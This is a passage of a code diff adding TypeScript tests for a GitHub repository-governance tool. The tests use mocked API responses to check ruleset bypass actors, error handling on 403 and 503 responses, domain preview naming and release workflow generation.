+        finalActorsByPath.set(
+          path,
+          actors.map((a) => a.actor_id)
+        )
+        return { ok: true, status: 200, data: {} as T }
+      }
+      return { ok: true, status: 200, data: {} as T }
+    }
+  }
+  const multiRes = await applyRepositoryGovernance(multiGh, {
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    dependabotPoolBranch: 'chore/dependabot',
+    eggyAppIds: [6149935, 9999999, 6300614]
+  })
+  assert.equal(multiRes.rulesetsApplied, true)
+  assert.deepEqual(finalActorsByPath.get('/repos/eggysh/demo/rulesets/2'), [6149935, 6300614])
+  assert.deepEqual(finalActorsByPath.get('/repos/eggysh/demo/rulesets/3'), [6149935, 6300614])
+  assert.deepEqual(finalActorsByPath.get('/repos/eggysh/demo/rulesets/6'), [6149935, 6300614])
+
+  // 3. Free-plan private repo HTTP 403 triggers safety rollback (`delete_branch_on_merge: false`) AND fails closed
+  for (const [mode, expectedPlan] of [
+    ['personal', /GitHub Pro/],
+    ['organization', /GitHub Team\/Enterprise/]
+  ] as const) {
+    const patchBodies: unknown[] = []
+    const blockedGh = {
+      repository: 'eggysh/private-demo',
+      async rest<T = unknown>(
+        path: string,
+        opts?: { method?: string; body?: unknown }
+      ): Promise<{ ok: boolean; status: number; data: T }> {
+        if (path === '/repos/eggysh/private-demo' && opts?.method === 'PATCH') {
+          patchBodies.push(opts.body)
+          return { ok: true, status: 200, data: {} as T }
+        }
+        if (path === '/repos/eggysh/private-demo') {
+          return { ok: true, status: 200, data: { default_branch: 'main', private: true } as T }
+        }
+        if (path === '/repos/eggysh/private-demo/git/ref/heads/dev') {
+          return { ok: true, status: 200, data: { object: { sha: 'abc1234' } } as T }
+        }
+        if (path.startsWith('/repos/eggysh/private-demo/rulesets')) {
+          return {
+            ok: false,
+            status: 403,
+            data: { message: 'Upgrade to GitHub Pro or make this repository public to enable this feature.' } as T
+          }
+        }
+        return { ok: true, status: 200, data: {} as T }
+      }
+    }
+    await assert.rejects(
+      () =>
+        applyRepositoryGovernance(blockedGh, {
+          mode,
+          mainBranch: 'main',
+          devBranch: 'dev'
+        }),
+      (err: unknown) => {
+        assert.ok(err instanceof UnsupportedPrivateRepoRulesetsError)
+        assert.match(err.message, expectedPlan)
+        return true
+      }
+    )
+    assert.deepEqual(patchBodies[patchBodies.length - 1], { delete_branch_on_merge: false })
+  }
+
+  assert.match(
+    formatUnsupportedPrivateRepoRulesetsMessage({
+      repository: 'eggysh/platform',
+      mode: 'organization',
+      mainBranch: 'main',
+      devBranch: 'dev'
+    }),
+    /GitHub Team\/Enterprise/
+  )
+
+  // 4. Transient non-422 failure during actor probing must NOT cache a partial bypass actor set
+  const seenProbeActors: number[][] = []
+  let failActorAOnce = true
+  const flakyGh = {
+    repository: 'eggysh/flaky-probe',
+    async rest<T = unknown>(
+      path: string,
+      opts?: { method?: string; body?: unknown }
+    ): Promise<{ ok: boolean; status: number; data: T }> {
+      if (path === '/repos/eggysh/flaky-probe') {
+        return { ok: true, status: 200, data: { default_branch: 'main', private: false } as T }
+      }
+      if (path === '/repos/eggysh/flaky-probe/git/ref/heads/dev') {
+        return { ok: true, status: 200, data: { object: { sha: 'abc1234' } } as T }
+      }
+      if (path.startsWith('/repos/eggysh/flaky-probe/rulesets?')) {
+        return {
+          ok: true,
+          status: 200,
+          data: [
+            { id: 1, name: 'Eggy main Protection' },
+            { id: 2, name: 'Eggy dev Protection' },
+            { id: 3, name: 'Eggy release Protection' },
+            { id: 4, name: 'Eggy SemVer Tag Protection' },
+            { id: 5, name: 'Eggy Floating Tag Protection' },
+          ] as T
+        }
+      }
+      if (opts?.method === 'PUT' && path.startsWith('/repos/eggysh/flaky-probe/rulesets/')) {
+        const body = opts.body as { bypass_actors?: Array<{ actor_id: number }> }
+        const ids = (Array.isArray(body?.bypass_actors) ? body.bypass_actors : []).map((a) => a.actor_id)
+        seenProbeActors.push(ids)
+        if (ids.includes(9999999)) {
+          return { ok: false, status: 422, data: { message: 'Not installed' } as T }
+        }
+        if (ids.length === 1 && ids[0] === 6149935 && failActorAOnce) {
+          failActorAOnce = false
+          return { ok: false, status: 503, data: { message: 'Temporary outage' } as T }
+        }
+        return { ok: true, status: 200, data: {} as T }
+      }
+      return { ok: true, status: 200, data: {} as T }
+    }
+  }
+  const flakyRes = await applyRepositoryGovernance(flakyGh, {
+    mode: 'personal',
+    mainBranch: 'main',
+    devBranch: 'dev',
+    eggyAppIds: [6149935, 9999999, 6300614]
+  })
+  // Subsequent ruleset (`Eggy release Protection`, id 3) must still include 6149935 & 6300614!
+  assert.equal(
+    seenProbeActors.some((ids) => ids.length === 2 && ids.includes(6149935) && ids.includes(6300614)),
+    true
+  )
+  assert.ok(flakyRes.warnings.some((w) => /HTTP 503/.test(w)))
+
+  // 5. Dotted production host preview keeps single-level normalized stage defaults (`docs-api-stg.eggy.sh`)
+  const dottedPreview = PresetsModule.resolveCustomDomainSubdomainsPreview({
+    rootDomain: 'docs.api.eggy.sh',
+  })
+  assert.equal(dottedPreview?.prodHost, 'docs.api.eggy.sh')
+  assert.equal(dottedPreview?.stgHost, 'docs-api-stg.eggy.sh')
+  assert.equal(dottedPreview?.hotfixHost, 'docs-api-hot.eggy.sh')
+  assert.equal(dottedPreview?.devHost, 'docs-api-dev.eggy.sh')
+
+  // 6. Explicit `publishPackage: false` omits the GitHub Packages `package:` job in standalone `release.yml`
+  for (const wfMode of ['split-actions', 'unified-action'] as const) {
+    const disabledPkgArtifacts = generateAllConfigurationArtifacts({
+      ...createDefaultUserConfiguration('general'),
+      owner: 'eggysh',
+      repoName: 'no-pkg-repo',
+      workflowMode: wfMode,
+      publishPackage: false,
+      publishGithubPackages: true,
+    })
+    const releaseYml =
+      disabledPkgArtifacts.find((f) => f.path === '.github/workflows/release.yml')?.content ?? ''
+    assert.equal(/\n  package:\n/.test(releaseYml), false, `${wfMode} must omit package job when publishPackage is false`)
+  }
 })
